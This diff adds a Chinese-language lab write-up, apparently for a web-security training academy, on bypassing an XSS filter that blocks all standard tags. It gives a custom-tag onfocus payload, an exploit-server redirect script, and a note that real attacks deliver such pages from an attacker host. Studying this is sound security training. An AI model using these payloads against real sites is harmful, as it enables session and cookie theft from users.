@@ -1,0 +1,19 @@
+## 本题比lab-06更进一步，所有 tags 都被禁
+但是自定义的标签不会被禁止，而且能正常存在
+比如 <xss id=x onfocus=alert(document.cookie) tabindex=1> 
+要注意的是onfocus不能被拦
+
+所以还是同理lab-06，爆破找出能用的events，结合自定义标签构造payload。
+tabindex是获取聚焦，细节不重要
+
+进入Exploit server，body改成：
+<script>
+location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+onfocus%3Dalert%28document.cookie%29%20tabindex=1%3E#x';
+</script>
+your-lab-id改成实际lab-id
+
+注意体会和实际攻击的贴合之处，实际攻击往往发送一个链接如：
+https://attacker.example/exploit.html
+这个html页面就是我们造好的页面，attacker.example就是攻击者服务器
+
+对于简单的XSS漏洞，直接构造https://victim.example/search?q=<script>...</script>即可
